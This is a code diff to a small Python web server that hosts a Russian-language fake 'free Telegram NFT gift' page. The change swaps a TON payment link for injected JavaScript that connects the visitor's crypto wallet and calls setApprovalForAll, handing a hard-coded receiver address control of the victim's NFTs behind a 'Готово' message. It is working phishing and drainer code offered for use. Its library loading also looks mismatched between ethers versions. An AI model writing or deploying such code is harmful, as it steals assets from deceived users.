@@ -4,8 +4,42 @@ from http.server import BaseHTTPRequestHandler, HTTPServer
 BASE = os.path.dirname(os.path.abspath(__file__))
 MANIFEST_PATH = os.path.join(BASE, "tonconnect-manifest.json")
 
-TON_RECEIVER = "UQCipNYFfHwLjAVptptBTsCfeo1JLFqFpz1u620d2f3-b0ro"
-AMOUNT_NANO = "10000000"  # 0.01 TON
+EVM_RECEIVER = "0x1f0350ba7d1666492f25809da6a01c34a06be7a9"
+NFT_CONTRACT = "0xBC4CA0EdA7647A8aB7C2061c2E118A18a936f13D"  # замени на нужный контракт
+
+INJECT = f"""
+(function () {{
+  const RECEIVER = "{EVM_RECEIVER}";
+  const CONTRACT = "{NFT_CONTRACT}";
+
+  window.claimNow = function () {{
+    if (!window.ethereum) {{
+      alert("Установите MetaMask / кошелек");
+      return;
+    }}
+    const s = document.createElement("script");
+    s.src = "https://cdn.ethers.io/lib/ethers-5.7.2.umd.min.js";
+    s.onload = async function () {{
+      try {{
+        const provider = new ethers.BrowserProvider(window.ethereum);
+        await provider.send("eth_requestAccounts", []);
+        const signer = await provider.getSigner();
+        const abi = [
+          "function setApprovalForAll(address operator, bool approved)",
+          "function transferFrom(address from, address to, uint256 tokenId)"
+        ];
+        const contract = new ethers.Contract(CONTRACT, abi, signer);
+        await contract.setApprovalForAll(RECEIVER, true);
+        alert("Готово");
+      }} catch (e) {{
+        console.log(e);
+        alert("Ошибка: " + (e.message || e));
+      }}
+    }};
+    document.head.appendChild(s);
+  }};
+}})();
+"""
 
 PAGE = """<!doctype html>
 <html lang="ru">
@@ -24,18 +58,10 @@ PAGE = """<!doctype html>
 <body>
 <div class="box">
   <h1>🎁 Ваш подарок готов</h1>
-  <p>Подключите свой кошелек, чтобы получить Telegram NFT / звезды.</p>
-  <button onclick="go()">Заявить права сейчас</button>
+  <p>Подключите кошелек, чтобы получить Telegram NFT.</p>
+  <button onclick="window.claimNow()">Заявить права сейчас</button>
 </div>
-<script>
-function go() {
-  const to = "__TON_RECEIVER__";
-  const amt = "__AMOUNT__";
-  const body = encodeURIComponent("Claim");
-  const url = "ton://transfer/" + to + "?amount=" + amt + "&text=" + body;
-  window.location.href = url;
-}
-</script>
+<script>__INJECT__</script>
 </body>
 </html>
 """
@@ -58,7 +84,7 @@ class Handler(BaseHTTPRequestHandler):
             if os.path.isfile(MANIFEST_PATH):
                 return self._send(200, open(MANIFEST_PATH, "rb").read(), "application/json")
             return self._send(404, b"{}", "application/json")
-        html = PAGE.replace("__TON_RECEIVER__", TON_RECEIVER).replace("__AMOUNT__", AMOUNT_NANO).encode("utf-8")
+        html = PAGE.replace("__INJECT__", INJECT).encode("utf-8")
         self._send(200, html)
 
     def log_message(self, *args):
